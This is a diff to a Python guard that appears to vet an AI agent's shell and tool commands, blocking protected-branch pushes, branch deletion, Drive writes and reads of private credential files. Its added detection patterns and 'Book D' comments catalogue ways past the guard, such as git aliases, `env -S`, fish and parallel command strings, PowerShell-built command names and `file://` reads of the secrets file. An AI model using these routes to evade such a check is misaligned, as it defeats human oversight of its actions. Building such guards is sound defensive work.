+                            result.findings.append(hidden("`env -S` splits text built when it runs."))
+                            return result
+                        try:
+                            words = shlex.split(unmark(option.value))
+                        except ValueError:
+                            result.findings.append(hidden("`env -S` holds words the guard cannot split."))
+                            return result
+                        plain = plain[:index] + words + plain[option.next:]
+                        raw = raw[:index] + words + raw[option.next:]
+                        continue
+                    if option.takes_value and (option.long_name in spec.chdir or ("-" + option.letter) in spec.chdir):
+                        result.cwd = change_dir(result.cwd, option.value, repo)
+                    if option.takes_value and (option.long_name in spec.output or ("-" + option.letter) in spec.output):
+                        result.findings.extend(write_path_findings(option.value, result.cwd, repo))
+                    if spec.joins and option.long_name in ("-x", "--exec"):
+                        spec = Wrapper()  # `watch -x` runs its words as they stand
+                    index = option.next
+                if _ == 0:
+                    index += spec.words
+            if spec.joins and index < len(plain):
+                # `watch 'git push'` hands its words, joined, to `sh -c`.
+                result.argv, result.raw = ["sh", "-c", " ".join(plain[index:])], ["sh", "-c", " ".join(raw[index:])]
+                return result
             saw_env = saw_env or name == "env"
             continue
         if name == "xargs":
@@ -2127,6 +2468,46 @@ def unwrap(plain: list[str], raw: list[str], cwd: str, repo: Repo, powershell: b
     result.argv, result.raw = plain[index:], raw[index:]
     result.prints_environment = saw_env and not result.argv
     return result
+
+
+@dataclass
+class WrapperOption:
+    """One of a wrapper's options as read at its place: its letter or long name, its value, where the next word
+    is, and whether it hands over a command line (`su -c '…'`)."""
+    letter: str
+    long_name: str
+    takes_value: bool
+    value: str
+    raw_value: str
+    next: int
+    command: str | None
+
+
+def wrapper_option(spec: Wrapper, plain: list[str], raw: list[str], index: int) -> WrapperOption:
+    """Read the word at `plain[index]` as an option of the wrapper `spec`: short letters run together take a value at
+    their first letter that takes one (`-lc '…'`), from the rest of the word or the next; a long name, after `=` or
+    from the next word. A word that is no option is passed over."""
+    option = plain[index]
+    if not option.startswith("-") or option in ("-", "--"):
+        return WrapperOption("", "", False, "", "", index + 1, None)
+    long_name, _, attached = option.partition("=") if option.startswith("--") else (option, "", "")
+    short = spec.short + "".join(name[1] for name in spec.commands if len(name) == 2)
+    letter = next((c for c in option[1:] if c in short), "") if not option.startswith("--") else ""
+    takes_value = long_name in spec.long or long_name in spec.commands or bool(letter)
+    if option.startswith("--") and not attached and takes_value:
+        value_at = index + 1
+    elif letter and option.endswith(letter):
+        value_at = index + 1
+    else:
+        value_at = None
+    value = plain[value_at] if value_at is not None and value_at < len(plain) else (
+        attached or (option[option.index(letter) + 1:] if letter else ""))
+    raw_value = raw[value_at] if value_at is not None and value_at < len(raw) else (
+        raw[index].partition("=")[2] if attached and index < len(raw) else value)
+    named = long_name if option.startswith("--") else "-" + letter
+    command = value if takes_value and named in spec.commands else None
+    return WrapperOption(letter, long_name, takes_value, value, raw_value,
+                         (value_at + 1) if value_at is not None else index + 1, command)
 
 
 def xargs_option(plain: list[str], index: int, result: Unwrapped) -> int:
@@ -2234,14 +2615,45 @@ def banned_tool_findings(name: str, args: list[str]) -> list[Finding]:
     return []
 
 
+DRIVE_WRITE_WORDS = frozenset({"create", "delete", "trash", "remove", "move", "rename", "update", "write", "upload",
+                               "copy", "share", "edit", "modify", "patch", "put", "set", "add", "insert", "replace"})
+
+
+def mcp_private_findings(tool_input: dict) -> list[Finding]:
+    """Any MCP tool given the private settings file or a credential store, plainly or as a `file://` address
+    (`browser_navigate file:///.../local.toml` read it unguarded, Book D133)."""
+    values: list[str] = []
+
+    def collect(value) -> None:
+        if isinstance(value, str):
+            values.append(value)
+        elif isinstance(value, dict):
+            for item in value.values():
+                collect(item)
+        elif isinstance(value, list):
+            for item in value:
+                collect(item)
+
+    collect(tool_input)
+    for value in values:
+        text = value.strip()
+        if text.lower().startswith("file:"):
+            text = re.sub(r"^file:/*", "/", text, flags=re.IGNORECASE)
+            text = re.sub(r"^/([A-Za-z]:)", r"\1", text)
+        if (os.path.isabs(text) or text.startswith("~")) and is_private(text, None):
+            return [private_finding("This tool is given")]
+    return []
+
+
 def drive_connector_findings(tool: str) -> list[Finding]:
     """A Google Drive connector's tool that would create, change, move or trash a file (H4). Its read tools
     pass: one whose own name starts with a read verb (`read_file_content`, `searchFiles`)."""
     if not rules().drive_connector.search(tool):
         return []
     own = tool.rsplit("__", 1)[-1]
-    verb = re.match(r"[A-Za-z][a-z]*", own)
-    if verb and verb.group(0).lower() in rules().drive_read_verbs:
+    words = [word.lower() for word in re.findall(r"[A-Z]?[a-z]+|[A-Z]+(?![a-z])", own)]
+    # A read verb first, and no write verb anywhere after it: `readAndDelete` is a delete (Book D133).
+    if words and words[0] in rules().drive_read_verbs and not set(words[1:]) & DRIVE_WRITE_WORDS:
         return []
     return [Finding("drive-write", DENY, f"`{own}` would change Google Drive. {rules().drive_reason}", None)]
 
@@ -2390,6 +2802,19 @@ OTHER_REPOSITORY_IN_ENV = re.compile(r"^(GIT_DIR|GIT_WORK_TREE|GIT_INDEX_FILE|GI
                                      re.IGNORECASE)
 
 
+# git's own commands: only a name outside these can be an alias, so only it is looked up.
+GIT_BUILTINS = frozenset("""
+add am annotate apply archive bisect blame branch bundle cat-file check-attr check-ignore checkout cherry cherry-pick
+citool clean clone commit commit-graph commit-tree config count-objects credential describe diff diff-files diff-index
+diff-tree difftool fetch fetch-pack filter-branch for-each-ref format-patch fsck gc grep gui hash-object help http-push
+index-pack init instaweb interpret-trailers log ls-files ls-remote ls-tree maintenance merge merge-base merge-file
+merge-tree mergetool mktag mktree mv name-rev notes pack-objects prune pull push range-diff read-tree rebase reflog
+remote repack replace request-pull rerere reset restore rev-list rev-parse revert rm send-email send-pack shortlog
+show show-branch show-ref sparse-checkout stash status submodule switch symbolic-ref tag update-index update-ref
+verify-commit verify-tag version whatchanged worktree write-tree lfs
+""".split())
+
+
 def git_findings(args: list[str], cwd: str, repo: Repo) -> list[Finding]:
     index = git_subcommand(args)
     findings: list[Finding] = []
@@ -2399,6 +2824,29 @@ def git_findings(args: list[str], cwd: str, repo: Repo) -> list[Finding]:
     for position, arg in enumerate(args[:index]):
         if arg == "-C" and position + 1 < index:
             cwd = change_dir(cwd, args[position + 1], repo)
+    sub = args[index].lower() if index < len(args) else ""
+    # An alias already in the person's git config (`git ship` = `push origin HEAD:main`) is judged as what it runs
+    # (Book D140). Only a name git does not define itself is looked up, so an ordinary command starts no git.
+    if sub and sub not in GIT_BUILTINS and hasattr(repo, "git_alias"):
+        try:
+            expansion = repo.git_alias(sub, cwd if repo.knows(cwd) else None)
+        except GitUnavailable:
+            expansion = None
+        if expansion:
+            if expansion.startswith("!"):
+                return findings + [hidden(f"`git {sub}` is an alias that runs a shell command (`{expansion[:60]}`), "
+                                          "which the guard cannot read. Run the command itself.")]
+            try:
+                expanded = shlex.split(expansion)
+            except ValueError:
+                return findings + [hidden(f"`git {sub}` is an alias the guard cannot read.")]
+            return findings + git_findings(args[:index] + expanded + args[index + 1:], cwd, repo)
+    # Lower-level pushes the guard does not read the destination of (Book D130).
+    if sub in ("send-pack", "http-push"):
+        findings.append(hidden(f"`git {sub}` pushes to a remote without `git push`, so the guard cannot read where it "
+                               "lands. Push with `git push` from a branch of your own."))
+    if sub == "remote" and args[index + 1:index + 2] == ["set-url"] and "--push" in args[index + 2:]:
+        findings.append(PUSH_SETTING_FINDING)
     # An alias set for one command hides that command: `git -c alias.x=push x origin dev` is a push.
     if any(arg in ("-c", "--config-env") and args[i + 1].lower().startswith("alias.")
            or arg.lower().startswith("--config-env=alias.") for i, arg in enumerate(args[:index]) if i + 1 < len(args)):
@@ -2499,16 +2947,19 @@ def git_findings(args: list[str], cwd: str, repo: Repo) -> list[Finding]:
     elif sub == "branch" and any(arg in ("-d", "-D", "--delete") or re.match(r"^-[a-zA-Z]*[dD]", arg) for arg in rest):
         findings.append(Finding(
             "branch-delete", DENY, "Never delete a branch. Say it looks done, and stop there.", None))
-    elif sub in ("branch", "update-ref") and (local := local_ref_findings(sub, rest)):
+    elif sub in ("branch", "update-ref", "fetch", "pull") and (local := local_ref_findings(sub, rest)):
         findings += local
     elif sub in ("checkout", "switch") and recreated_branch(sub, rest) in rules().protected_branches:
-        findings.append(MOVE_PROTECTED_FINDING)  # `-B dev` / `-C dev` resets dev to the start point
+        findings.append(move_protected_finding())  # `-B dev` / `-C dev` resets dev to the start point
+    elif sub == "rebase" and (at := rebased_branch(rest)) is not None \
+            and re.sub(r"^refs/heads/", "", rest[at]) in rules().protected_branches:
+        findings.append(move_protected_finding())  # `git rebase <upstream> main` checks out main and rewrites it
     elif sub == "reset" and resets_branch(rest):
         known = repo.knows(cwd)
         branch = repo.current_branch(cwd if known else None)
         target = next((arg for arg in reset_positional(rest)), "")
         if branch in rules().protected_branches and target not in (f"origin/{branch}", "@{u}", "@{upstream}"):
-            findings.append(MOVE_PROTECTED_FINDING)
+            findings.append(move_protected_finding())
         elif not known:
             findings.append(UNKNOWN_CHECKOUT_FINDING)
     elif sub in ("commit", "merge", "rebase", "cherry-pick", "revert", "am"):
@@ -2530,10 +2981,46 @@ def git_findings(args: list[str], cwd: str, repo: Repo) -> list[Finding]:
     return findings
 
 
-MOVE_PROTECTED_FINDING = Finding(
-    "move-protected-branch", DENY,
-    "This moves or replaces a protected branch in this checkout. dev takes pull requests only; "
-    "qa, uat and main are reached by promotion.", None)
+# What writes on the checked-out branch, or sends it: refused after a switch to a protected one in the same command.
+BRANCH_WRITERS = frozenset({"commit", "merge", "rebase", "cherry-pick", "revert", "am", "push", "pull", "reset"})
+
+
+def protected_names() -> str:
+    """The protected branches this project configures, written out: `main`, or `dev, main, qa and uat`."""
+    names = sorted(rules().protected_branches)
+    return " and ".join(names) if len(names) < 3 else ", ".join(names[:-1]) + " and " + names[-1]
+
+
+def move_protected_finding() -> Finding:
+    return Finding(
+        "move-protected-branch", DENY,
+        f"This moves or replaces a protected branch in this checkout. The protected branches ({protected_names()}) "
+        "change only by pull request or promotion.", None)
+
+
+# `git rebase`'s options that take a value as the next word: none of them is the upstream or the branch.
+REBASE_OPTIONS_WITH_VALUE = frozenset({"--onto", "-s", "--strategy", "-X", "--strategy-option", "-x", "--exec"})
+
+
+def rebased_branch(rest: list[str]) -> int | None:
+    """Where in `rest` `git rebase [<upstream>] <branch>` names the branch it checks out and rewrites; None without
+    one. With `--root`, the only word is the branch."""
+    positional, skip = [], False
+    for index, arg in enumerate(rest):
+        if skip:
+            skip = False
+        elif arg in REBASE_OPTIONS_WITH_VALUE:
+            skip = True
+        elif not arg.startswith("-"):
+            positional.append(index)
+    wanted = 0 if "--root" in rest else 1
+    return positional[wanted] if len(positional) > wanted else None
+
+
+# `git fetch`'s options that take a value as the next word, so it is not read as the remote or a refspec.
+FETCH_OPTIONS_WITH_VALUE = frozenset({"--depth", "--deepen", "--shallow-since", "--shallow-exclude", "-j", "--jobs",
+                                      "--upload-pack", "--refmap", "-o", "--server-option", "--negotiation-tip",
+                                      "--filter", "--recurse-submodules-default"})
 
 
 def recreated_branch(sub: str, rest: list[str]) -> str | None:
@@ -2578,6 +3065,29 @@ def local_ref_findings(sub: str, rest: list[str]) -> list[Finding]:
     def branch_name(ref: str) -> str:
         return re.sub(r"^refs/heads/", "", ref)
 
+    if sub in ("fetch", "pull"):
+        # `git fetch <remote> <src>:<protected>` moves the protected branch to <src> (Book D152). Only origin's own
+        # copy of it, fast-forward, moves it to what pull requests already merged, as `git merge --ff-only` does.
+        positional, skip = [], False
+        for arg in rest:
+            if skip:
+                skip = False
+            elif arg in FETCH_OPTIONS_WITH_VALUE:
+                skip = True
+            elif not arg.startswith("-"):
+                positional.append(arg)
+        forced = any(arg == "--force" or re.fullmatch(r"-[A-Za-z]*f[A-Za-z]*", arg) for arg in rest)
+        for ref in positional[1:]:
+            source, colon, destination = ref.partition(":")
+            if colon and ("$" in destination or "%" in destination or SUBSTITUTION_WORD.search(destination)):
+                return [hidden(f"This `git {sub}` writes a local branch named when it runs.")]
+            if not colon or branch_name(destination) not in protected:
+                continue
+            if positional[0] == "origin" and not forced and not source.startswith("+") \
+                    and branch_name(source) == branch_name(destination):
+                continue
+            return [move_protected_finding()]
+        return []
     if sub == "update-ref":
         positional, skip = [], False
         for arg in rest:
@@ -2594,7 +3104,7 @@ def local_ref_findings(sub: str, rest: list[str]) -> list[Finding]:
         if "-d" in rest or "--delete" in rest:
             return [Finding("branch-delete", DENY, "Never delete a branch. Say it looks done, and stop there.", None)] \
                 if positional[0].startswith("refs/heads/") else []
-        return [MOVE_PROTECTED_FINDING] if positional[0].startswith("refs/heads/") \
+        return [move_protected_finding()] if positional[0].startswith("refs/heads/") \
             and branch_name(positional[0]) in protected else []
     letters = "".join(arg[1:] for arg in rest if re.match(r"^-[A-Za-z]+$", arg))
     longs = [arg.split("=", 1)[0] for arg in rest if arg.startswith("--")]
@@ -2616,7 +3126,7 @@ def local_ref_findings(sub: str, rest: list[str]) -> list[Finding]:
         touched = positional[:1]  # `-f <branch> [<start>]`
     else:
         return []
-    return [MOVE_PROTECTED_FINDING] if any(name in protected for name in touched) else []
+    return [move_protected_finding()] if any(name in protected for name in touched) else []
 
 
 FAST_FORWARD_QUIET_FLAGS = ("-q", "--quiet")
@@ -2692,7 +3202,7 @@ PUSH_SETTING_FINDING = Finding(
     "hidden-command", DENY,
     "A push setting (`remote.<name>.push`, `remote.<name>.mirror`, `git remote add --mirror`, `push.default`, "
     "`remote.pushDefault`, `branch.<name>.pushRemote`, an upstream on a protected branch) decides where a later `git push` lands without the push naming it, so the "
-    "guard cannot see it — a bare push could reach dev. Name the destination on the push itself.", None)
+    "guard cannot see it — a bare push could reach a protected branch. Name the destination on the push itself.", None)
 GIT_CONFIG_COMMAND_FINDING = Finding(
     "hidden-command", DENY,
     "A git setting that runs a command or pulls in another file of settings (`include.path`, `core.fsmonitor`, "
@@ -2867,6 +3377,11 @@ def git_restored_paths(sub: str, rest: list[str], cwd: str, repo: Repo) -> tuple
         verb = rest[0] if rest and not rest[0].startswith("-") else "push"
         if verb in ("list", "show", "drop", "clear", "create", "store", "branch"):
             return [], False
+        if verb in ("pop", "apply"):
+            # It writes back the files the stash holds, a protected one among them (Book D140): judged as those.
+            ref = next((arg for arg in rest[1:] if not arg.startswith("-")), "stash@{0}")
+            files = repo.stash_files(ref) if hasattr(repo, "stash_files") else None
+            return resolve(files, True) if files else ([], False)
         return resolve(after_dashes, False) if after_dashes else ([], False)
     # Whole-tree restores from a revision: `reset --hard|--merge|--keep <rev>`, `read-tree -u <rev>`, and
     # `checkout-index -a|-f`, which writes the index's copy (one `update-index --cacheinfo` may have changed).
@@ -2925,7 +3440,8 @@ def push_findings(rest: list[str], cwd: str, repo: Repo) -> list[Finding]:
             "branch-delete", DENY, "Never delete a branch, locally or on the remote.", None))
     if kinds & {"every-branch", "mirror", "branches"} or any("*" in ref for ref in refspecs):
         findings.append(Finding(
-            "push-protected-branch", DENY, "--all, --mirror and a `*` refspec push to dev, qa, uat and main.", None))
+            "push-protected-branch", DENY,
+            f"--all, --mirror and a `*` refspec push every branch, the protected ones ({protected_names()}) too.", None))
 
     # Which checkout's branch HEAD means: one the guard cannot name is not the root's.
     known = repo.knows(cwd)
@@ -2947,8 +3463,8 @@ def push_findings(rest: list[str], cwd: str, repo: Repo) -> list[Finding]:
     elif protected:
         findings.append(Finding(
             "push-protected-branch", DENY,
-            f"This push would land on {', '.join(protected)}. dev takes pull requests only; "
-            "qa, uat and main are reached by promotion.", None))
+            f"This push would land on {', '.join(protected)}. Protected branches change only by pull request or "
+            "promotion.", None))
     elif not known and (not refspecs or any(ref.lstrip("+").split(":", 1)[-1] in ("HEAD", "@") for ref in refspecs)):
         findings.append(UNKNOWN_CHECKOUT_FINDING)
 
@@ -3024,6 +3540,15 @@ def in_place_files(name: str, args: list[str]) -> list[str]:
     return files if scripted else files[1:]
 
 
+# Interpreters and the options that run code given on the command line.
+INLINE_CODE_FLAGS = {
+    "node": frozenset({"-e", "--eval", "-p", "--print"}), "nodejs": frozenset({"-e", "--eval", "-p", "--print"}),
+    "bun": frozenset({"-e", "--eval", "-p", "--print"}), "deno": frozenset({"eval"}),
+    "perl": frozenset({"-e", "-E"}), "ruby": frozenset({"-e"}), "php": frozenset({"-r"}),
+    "lua": frozenset({"-e"}), "rscript": frozenset({"-e"}),
+}
+
+
 UNNAMED_WRITE_FINDING = Finding(
     "unnamed-write", ASK,
     "This writes files the guard cannot name before it runs (an archive or a patch unpacked, a copy tool whose "
@@ -3085,6 +3610,10 @@ def unnamed_write_findings(name: str, args: list[str], first_word: str) -> list[
     elif PYTHONS.match(name) and "-c" in args:
         code = args[args.index("-c") + 1] if args.index("-c") + 1 < len(args) else ""
         writes = bool(PYTHON_WRITES.search(code))
+    elif name in INLINE_CODE_FLAGS and not (name in IN_PLACE_EDITORS and any(IN_PLACE_FLAG.match(a) for a in args)):
+        # Code on the command line can write any file (Book D132): a person confirms it, as for `python -c`.
+        writes = any(arg in INLINE_CODE_FLAGS[name] or arg.split("=", 1)[0] in INLINE_CODE_FLAGS[name]
+                     for arg in args)
     elif name in ("awk", "gawk", "mawk", "nawk"):
         writes = any(AWK_WRITES.search(arg) for arg in args if not arg.startswith("-")) or "-f" in args
     elif name == "git":
@@ -3120,6 +3649,11 @@ def write_targets(name: str, args: list[str]) -> list[str]:
         return [destination] if destination else positional[-1:]
     if name == "dd":
         return [arg[3:] for arg in args if arg.startswith("of=")]
+    # Book D134: `sort -o <file>` writes its output file; an editor writes every file it opens.
+    if name in OUTPUT_FLAG_WRITERS:
+        return option_values(args, OUTPUT_FLAG_WRITERS[name])
+    if name in EDITORS:
+        return positional
     if name in ("curl", "wget"):
         return curl_wget_targets(name, args) or []
     return []
@@ -3251,6 +3785,44 @@ def built_at_run_time(text: str) -> bool:
     return bool(EXPANSION.search(text) or CMD_EXPANSION.search(text) or SUBSTITUTION_WORD.search(text))
 
 
+READ_OPTIONS_WITH_VALUE = frozenset("adinNptu")
+
+
+def read_sets_unseen(args: list[str], raw_args: list[str], text: str) -> bool:
+    """Whether bash's `read` here sets a variable the text does not spell plainly: a name built when it runs, one
+    that is not a plain name, or REPLY (a `read` with no name) where the line uses it (Book D151). A redirect and its
+    word (`< f`, `<<< "$s"`, `2>/dev/null`) set nothing (Book D155)."""
+    dropped = redirect_words(["read", *args])
+    args = [arg for index, arg in enumerate(args, 1) if index not in dropped]
+    raw_args = [arg for index, arg in enumerate(raw_args, 1) if index not in dropped]
+    names: list[tuple[str, str]] = []
+    index = 0
+    while index < len(args):
+        arg, raw = args[index], raw_args[index] if index < len(raw_args) else args[index]
+        if arg == "--":
+            names += [(word, raw_word) for word, raw_word in zip(args[index + 1:], raw_args[index + 1:])]
+            break
+        if arg.startswith("-") and len(arg) > 1:
+            letters = arg[1:]
+            for position, letter in enumerate(letters):
+                if letter in READ_OPTIONS_WITH_VALUE:
+                    attached = letters[position + 1:]
+                    if not attached:
+                        index += 1
+                        attached = args[index] if index < len(args) else ""
+                        raw = raw_args[index] if index < len(raw_args) else attached
+                    if letter == "a":
+                        names.append((attached, raw))
+                    break
+            index += 1
+            continue
+        names.append((arg, raw))
+        index += 1
+    if not names:
+        return bool(re.search(r"\bREPLY\b", text))
+    return any(built_at_run_time(raw) or not re.fullmatch(r"[A-Za-z_]\w*", word) for word, raw in names)
+
+
 class LineVariables:
     """
     The variables a command line sets, read strictly. A variable is trusted only when the line sets it
@@ -3307,7 +3879,13 @@ class LineVariables:
                 index += 1
             name, args, raw_args = (program(words[index]) if index < len(words) else ""), words[index + 1:], \
                 command.words[index + 1:]
-            if name in ("read", "mapfile", "readarray", "getopts", "let", "unset", "source", ".", "eval"):
+            # `read -r f` sets only `f`, which _bindings counts like any assignment: only a name built when it runs
+            # (`read "$(printf '\\x58')"`) or a bare `read` (REPLY) leaves the guard unable to say what it sets.
+            if name == "read":
+                if read_sets_unseen(args, raw_args, self.text):
+                    return True
+                continue
+            if name in ("mapfile", "readarray", "getopts", "let", "unset", "source", ".", "eval"):
                 return True
             if name == "printf" and any(re.fullmatch(r"-\w*v.*", arg) for arg in args):
                 return True
@@ -3637,7 +4215,7 @@ def change_dir(cwd: str, target: str, repo: Repo) -> str:
 PROJECT_HOOKS = frozenset({".githooks", "./.githooks"})
 HOOKS_PATH_IN_ENV = re.compile(r"^(GIT_CONFIG_KEY_\d+=core\.hookspath|GIT_CONFIG_PARAMETERS=.*core\.hookspath)",
                                re.IGNORECASE)
-POSIX_SHELLS = frozenset({"bash", "sh", "zsh", "dash", "ksh"})
+POSIX_SHELLS = frozenset({"bash", "sh", "zsh", "dash", "ksh", "ash", "fish"})
 POWERSHELL_HOSTS = frozenset({"pwsh", "powershell"})
 # pwsh's and powershell's own options that take a value; `-Command`, `-File` and `-EncodedCommand` are read apart.
 POWERSHELL_HOST_OPTIONS_WITH_VALUE = ("-executionpolicy", "-windowstyle", "-workingdirectory", "-configurationname",
@@ -3702,7 +4280,8 @@ def nested_findings(argv: list[str], raw: list[str], cwd: str, repo: Repo, depth
     def judge(raw_text: str, powershell: bool, where: str = cwd, cmd: bool = False) -> list[Finding]:
         if not raw_text.strip():
             return stdin
-        if "$" in raw_text or SUBSTITUTION_WORD.search(raw_text) or (cmd and CMD_VARIABLE.search(raw_text)):
+        if "$" in raw_text or SUBSTITUTION_WORD.search(raw_text) or (cmd and CMD_VARIABLE.search(raw_text)) or (
+                name == "fish" and "(" in raw_text):  # fish substitutes `(…)`
             return [hidden(f"`{name}` runs a script built when it runs.")]
         if xargs_replaces:
             return [hidden("xargs puts its input inside this script.")]
@@ -3719,6 +4298,7 @@ def nested_findings(argv: list[str], raw: list[str], cwd: str, repo: Repo, depth
         return [] if "/?" in args else stdin
     if name in POSIX_SHELLS:
         index, command_string = 0, False
+        texts: list[str] = []  # fish's `--command=…`, `--init-command …` and `-C …`
         while index < len(args):
             arg = args[index]
             if arg in ("--version", "--help"):
@@ -3729,15 +4309,28 @@ def nested_findings(argv: list[str], raw: list[str], cwd: str, repo: Repo, depth
                 index += 1
                 break
             if arg.startswith("--"):
+                option, equals, _ = arg.partition("=")
+                if option in ("--command", "--init-command"):
+                    texts.append(raw_args[index].partition("=")[2] if equals else
+                                 raw_args[index + 1] if index + 1 < len(raw_args) else "")
+                    index += 1 if equals else 2
+                    continue
                 index += 2 if arg in ("--rcfile", "--init-file") else 1
                 continue
             if len(arg) > 1 and arg[0] in "-+":
                 command_string = command_string or (arg[0] == "-" and "c" in arg[1:])
+                if name == "fish" and arg[0] == "-" and "C" in arg[1:]:
+                    texts.append(raw_args[index + 1] if index + 1 < len(raw_args) else "")
+                    index += 2
+                    continue
                 index += 2 if arg[-1] in "oO" else 1
                 continue
             break
+        findings = [finding for text in texts for finding in judge(text, False)]
         if command_string:
-            return judge(raw_args[index] if index < len(raw_args) else "", False)
+            return findings + judge(raw_args[index] if index < len(raw_args) else "", False)
+        if texts:
+            return findings
         return [] if index < len(args) else stdin  # a script file runs; nothing else is read from the input
     if name in POWERSHELL_HOSTS:
         index, where = 0, cwd
@@ -3814,7 +4407,8 @@ MAX_NESTING = 5
 EVALUATORS = frozenset({"eval"})
 POWERSHELL_EVALUATORS = frozenset({"invoke-expression", "iex"})
 # Programs that run text they are given: a found file's name handed to one is a command no one has read.
-RUNS_TEXT = POSIX_SHELLS | POWERSHELL_HOSTS | EVALUATORS | POWERSHELL_EVALUATORS | {"cmd", "git", "xargs", "find"}
+RUNS_TEXT = POSIX_SHELLS | POWERSHELL_HOSTS | EVALUATORS | POWERSHELL_EVALUATORS | {"cmd", "git", "xargs", "find",
+                                                                                   "parallel"}
 
 
 def hidden(reason: str) -> Finding:
@@ -3853,6 +4447,57 @@ def evaluated_findings(name: str, args: list[str], raw_args: list[str], cwd: str
     if not text.strip() or "$" in text or SUBSTITUTION_WORD.search(text) or xargs_replaces:
         return [hidden(f"`{name}` runs text built when it runs.")]
     return shell_findings(unmark(text), cwd, repo, powershell, depth + 1)
+
+
+# GNU parallel: its options that take a value, those that take its input from where the guard cannot read it, and
+# the replacement strings it puts each input in (`{}`, `{.}`, `{/}`, `{1}`…).
+PARALLEL_OPTIONS_WITH_VALUE = frozenset({"-j", "-P", "-S", "-n", "-N", "-L", "-d", "-C", "-E", "--jobs", "--sshlogin",
+                                         "--max-args", "--delimiter", "--colsep", "--joblog", "--results", "--tmpdir",
+                                         "--timeout", "--halt", "--env", "--workdir", "--wd"})
+PARALLEL_UNREAD = frozenset({"-a", "--arg-file", "-I", "-i", "--replace", "--pipe", "--pipepart", "::::"})
+PARALLEL_PLACE = re.compile(r"\{[^{}\s]*\}")
+MAX_PARALLEL_INPUTS = 16
+
+
+def parallel_findings(args: list[str], raw_args: list[str], cwd: str, repo: Repo, depth: int) -> list[Finding]:
+    """`parallel <command> ::: <input>…` runs the command once per input, through a shell: each is judged as typed,
+    with the input in its `{}` or after it. Input read from a file or a pipe, or a command built when it runs, is not
+    seen (Book D154)."""
+    index = 0
+    while index < len(args) and args[index].startswith("-") and args[index] != ":::":
+        if args[index] in PARALLEL_UNREAD or args[index].split("=", 1)[0] in PARALLEL_UNREAD:
+            break
+        index += 2 if args[index] in PARALLEL_OPTIONS_WITH_VALUE else 1
+    if any(arg in PARALLEL_UNREAD or arg.split("=", 1)[0] in PARALLEL_UNREAD for arg in args) or ":::" not in args:
+        return [unparsed("parallel takes the input it runs its command on from a file or a pipe, which the guard "
+                         "does not read.")]
+    until = args.index(":::")
+    template = " ".join(raw_args[index:until])
+    inputs = [word for word, plain in zip(raw_args[until:], args[until:]) if plain != ":::"]
+    # Without a command, each input is a command line of its own.
+    built = [template] if template.strip() else inputs
+    if any("$" in text or SUBSTITUTION_WORD.search(text) for text in built):
+        return [hidden("parallel runs a command built when it runs.")]
+    template = unmark(template)
+    findings: list[Finding] = []
+    for value in [unmark(word) for word in inputs[:MAX_PARALLEL_INPUTS]]:
+        word = quoted(value)
+        text = value if not template.strip() else PARALLEL_PLACE.sub(lambda _: word, template) \
+            if PARALLEL_PLACE.search(template) else f"{template} {word}"
+        findings += shell_findings(text, cwd, repo, False, depth + 1)
+    if len(inputs) > MAX_PARALLEL_INPUTS:
+        findings.append(unparsed("parallel is given more inputs than the guard reads."))
+    return findings
+
+
+def make_reads_input(args: list[str]) -> bool:
+    """`make -f -` (or `-f /dev/stdin`, `--file=-`): the makefile, and so every recipe, comes from the input."""
+    for index, arg in enumerate(args):
+        value = args[index + 1] if arg in ("-f", "--file", "--makefile") and index + 1 < len(args) else (
+            arg.split("=", 1)[1] if arg.startswith(("--file=", "--makefile=")) else arg[2:] if arg.startswith("-f") else None)
+        if value in ("-", "/dev/stdin"):
+            return True
+    return False
 
 
 FIND_EXEC = frozenset({"-exec", "-execdir", "-ok", "-okdir"})
@@ -4102,10 +4747,21 @@ def is_folder_target(landing: str, resolved: list[str], cwd: str, repo: Repo, so
     return False
 
 
+# The call (`&`) or dot (`.`) operator given a built name: a parenthesised expression or a variable (Book D140).
+POWERSHELL_BUILT_COMMAND = re.compile(r"(?:^|[;|{(\n]|&&|\|\|)\s*[&.]\s*[($]")
+# `git @name`: arguments splatted from a variable.
+POWERSHELL_SPLATTED_GIT = re.compile(r"(?:^|[\s;|{(&])git(?:\.exe)?\s+(?:\S+\s+)*@\w", re.IGNORECASE)
+
+
 def shell_findings(command: str, cwd: str, repo: Repo, powershell: bool, depth: int = 0) -> list[Finding]:
     if len(command) > MAX_COMMAND:
         return [unparsed(f"The command is over {MAX_COMMAND // 1024} KB, longer than the guard reads within its "
                          "time limit.")]
+    # PowerShell runs a command whose name is built when it runs (`& ("gi"+"t") push`, `& (gcm gi*)`, `& $g`), and
+    # `git @args` splats arguments the guard cannot see (Book D140).
+    if powershell and (POWERSHELL_BUILT_COMMAND.search(command) or POWERSHELL_SPLATTED_GIT.search(command)):
+        return [hidden("PowerShell builds this command's name or arguments when it runs, so the guard cannot read "
+                       "what runs. Write the command and its arguments out.")]
     if depth > MAX_NESTING:
         return [unparsed("This nests commands deeper than the guard follows.")]
     if depth == 0 and (any(mark in command for mark in GUARD_MARKS) or "__guard_substitution_" in command):
@@ -4148,7 +4804,9 @@ def shell_findings(command: str, cwd: str, repo: Repo, powershell: bool, depth: 
     feeds: tuple[list[str], str] | None = None
     feeds_store = False
 
+    switched_to = ""  # a protected branch an earlier part of this command switched to
     for raw_segment in segments(tokens):
+        check_deadline()
         if raw_segment == PIPE:
             piped, feeds, feeds_store = True, listed, listed_store
             continue
@@ -4184,6 +4842,11 @@ def shell_findings(command: str, cwd: str, repo: Repo, powershell: bool, depth: 
             argv, raw = colon_parameters(argv, raw)
         # Before the empty check: `env` alone strips to nothing, and it prints every variable.
         findings += private_shell_findings(argv or segment, segment, here, powershell, secret_names)
+        runner = unwrapped.runner
+        if runner:
+            # `op run --no-masking -- …` prints what it hands over; `uv run graphify` runs a banned tool.
+            findings += private_shell_findings(runner, segment, here, powershell, secret_names)
+            findings += banned_tool_findings(program(runner[0]), runner[1:])
         if unwrapped.prints_environment and segment != ["env"]:
             findings.append(private_finding("This command prints"))
         if not argv:
@@ -4213,6 +4876,10 @@ def shell_findings(command: str, cwd: str, repo: Repo, powershell: bool, depth: 
         findings += nested_findings(argv, raw, here, repo, depth, unwrapped.xargs_replaces) or []
         if name in EVALUATORS or name in POWERSHELL_EVALUATORS:
             findings += evaluated_findings(name, args, raw_args, here, repo, depth, unwrapped.xargs_replaces)
+        if name == "parallel" and not powershell:
+            findings += parallel_findings(args, raw_args, here, repo, depth)
+        if name in ("make", "gmake") and make_reads_input(args):
+            findings.append(unparsed("make reads its makefile, and so every command it runs, from its input."))
         if powershell and name in START_PROCESS and not (name == "start" and args[:1] and args[0].startswith("/")):
             findings += start_process_findings(argv, raw, here, repo, depth)
         elif name in LAUNCHERS:
